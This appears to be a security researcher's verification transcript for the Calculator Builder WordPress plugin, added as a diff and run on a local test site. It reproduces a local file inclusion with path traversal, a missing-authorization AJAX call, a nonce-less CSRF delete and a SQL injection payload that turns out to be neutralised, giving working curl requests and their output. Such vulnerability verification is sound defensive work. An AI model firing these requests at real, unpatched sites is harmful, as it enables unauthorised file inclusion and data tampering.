@@ -1,0 +1,103 @@
+# Calculator Builder — verification transcript
+# Date: 2026-12-10   WP: 6.7 (docker-test)   PHP 8.2   SITE: http://localhost:8090
+# Roles: admin (ID1), editor1 (ID2), low1 = subscriber (ID4)
+# Plugin versions compared: 1.6.2 (vulnerable) vs 1.6.3 (patched / latest)
+
+############################################################################
+# 1) CVE-2025-26760 — Local File Inclusion via `tab` -> include_once()
+############################################################################
+
+Marker file planted inside the web container:
+  $ docker exec docker-test-wordpress-1 sh -c \
+      'echo "<?php echo \"CB-LFI-MARKER-INCLUDED\"; ?>" > /tmp/cb_lfi_marker.php'
+
+--- 1.6.3 (patched) -------------------------------------------------------
+  $ wp plugin list | grep calculator
+  calculator-builder   active   none   1.6.3
+  $ curl -b admin.jar "http://localhost:8090/wp-admin/admin.php?page=calchub&tab=/tmp/cb_lfi_marker"
+  -> (no marker; falls back to the list tab)
+  $ curl ... "?page=calchub&tab=list" | grep CalcHub
+  CalcHub                                              # page works normally
+
+--- 1.6.2 (vulnerable) -----------------------------------------------------
+  $ wp plugin list | grep calculator
+  calculator-builder   active   available   1.6.2   1.6.3
+  $ curl -b admin.jar "http://localhost:8090/wp-admin/admin.php?page=calchub&tab=/tmp/cb_lfi_marker"
+  CB-LFI-MARKER-INCLUDED                               # arbitrary file included -> LFI
+  $ curl -b admin.jar "http://localhost:8090/wp-admin/admin.php?page=calchub&tab=../cb_lfi_marker"
+  CB-LFI-MARKER-INCLUDED                               # path traversal also works
+
+--- privilege boundary (1.6.2) --------------------------------------------
+  subscriber low1 ->  HTTP 403  "Sorry, you are not allowed to access this page."
+  editor1         ->  HTTP 403
+  admin           ->  HTTP 200  (marker included)
+  => the LFI requires the manage_options capability (Administrator).
+
+Fix (sha256):
+  1.6.2 admin/page-main.php  259e48737220c7011e99d3d7b98d1cf91bcc6361a2ceb6d2efc248fcc85e01a7
+  1.6.3 admin/page-main.php  0c3c9b67c4e729d74ece97505cdd5c47408411eef6a034a19955e4b5000823a8
+
+############################################################################
+# 2) Missing Authorization — wp_ajax_calchub_hide_notice (1.6.3)
+############################################################################
+
+  $ wp option get calchub_notice_status        # BEFORE
+  Error: Could not get 'calchub_notice_status' option. Does it exist?
+
+  # login as Subscriber 'low1' (role=subscriber) and call the action with NO nonce
+  $ curl -b low1.jar -X POST http://localhost:8090/wp-admin/admin-ajax.php \
+        --data "action=calchub_hide_notice"
+  0
+  HTTP=200
+
+  $ wp option get calchub_notice_status        # AFTER
+  read
+  => a Subscriber changed the option; the handler has no capability / nonce check.
+
+  For contrast, the write path IS protected:
+  wp_ajax_calchub_save_calc  -> requires manage_options + nonce 'calchub_save_action'
+
+############################################################################
+# 3) CSRF — nonce-less bulk delete (1.6.3)
+############################################################################
+
+  # seed two rows
+  $ wp db query "INSERT INTO wp_calculator_builder (title,form,formula,tag)
+                 VALUES ('CSRF-A','','','a'),('CSRF-B','','','b');"
+  BEFORE:  id=2 CSRF-A ;  id=3 CSRF-B
+
+  # cross-site-style POST as administrator, NO nonce
+  $ curl -b admin.jar -X POST "http://localhost:8090/wp-admin/admin.php?page=calchub" \
+        --data "action=delete-items" --data "ID[]=2"
+  HTTP=200
+
+  AFTER:   id=3 CSRF-B                       # CSRF-A was deleted without any nonce
+  => CalcHub_List_Table::process_bulk_action() performs no check_admin_referer()/nonce check.
+
+############################################################################
+# 4) Opengrep scanner hits that are NOT exploitable (WP magic-quotes)
+############################################################################
+
+  # tag filter builds "SELECT * FROM wp_calculator_builder WHERE tag='$tag_search' ..."
+  # (inc/class-calchub-list-table.php:273,278  and class-calchub-export-import.php:127)
+
+  $ wp db query "SELECT id,title FROM wp_calculator_builder WHERE tag='nonexistent' OR '1'='1';"
+  id  title
+  3   CSRF-B                                   # raw query WOULD inject...
+
+  $ # ...but over HTTP the same payload is neutralised, because the value is taken from
+  $ # $_REQUEST without wp_unslash() and WordPress has already backslash-escaped the quote:
+  $ curl -b admin.jar -G "http://localhost:8090/wp-admin/admin.php" \
+        --data-urlencode "page=calchub" --data-urlencode "tag=nonexistent' OR '1'='1" | grep -c CSRF-B
+  0                                            # quote escaped -> no injection
+
+############################################################################
+# Scan artefacts
+############################################################################
+#   scan-results/calculator-builder.json        (WordPress ruleset, 22 findings)
+#   scan-results/calculator-builder.sarif       (WordPress ruleset, SARIF)
+#   scan-results/calculator-builder-php.json    (p/php ruleset, 10 findings)
+#
+#   wp-rules breakdown: 17x wp-missing-direct-access-check (index.php stubs, FP)
+#                        4x wp-ajax-hook-missing-auth  (1 true positive = finding #2)
+#                        1x wp-open-redirect-audit     (FALSE POSITIVE)
